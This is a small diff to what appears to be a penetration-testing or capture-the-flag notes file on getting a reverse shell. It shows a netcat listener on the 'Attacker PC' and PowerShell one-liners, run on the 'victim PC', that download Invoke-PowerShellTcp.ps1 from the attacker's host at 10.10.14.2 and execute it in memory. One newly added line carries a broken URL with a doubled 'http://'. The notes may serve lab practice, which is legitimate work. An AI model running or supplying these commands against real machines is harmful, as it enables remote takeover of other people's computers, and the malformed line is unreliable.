@@ -10,5 +10,6 @@ In Attacker PC
 * `nc -nlvp 443`
 
 In victim PC, to download psl
-* `Powershell -c iex(new-object net.webclient).downloadstring( 'http://10.10.14.2/Invoke-PowerShellTcp.ps1’)`
+* `Powershell -c iex(new-object net.webclient).downloadstring('http://10.10.14.2/Invoke-PowerShellTcp.ps1')`
+* `powershell.exe "IEX(New-Object Net.WebClient).downloadString('http://http://10.10.14.2/Invoke-PowerShellTcp.ps1')"
 
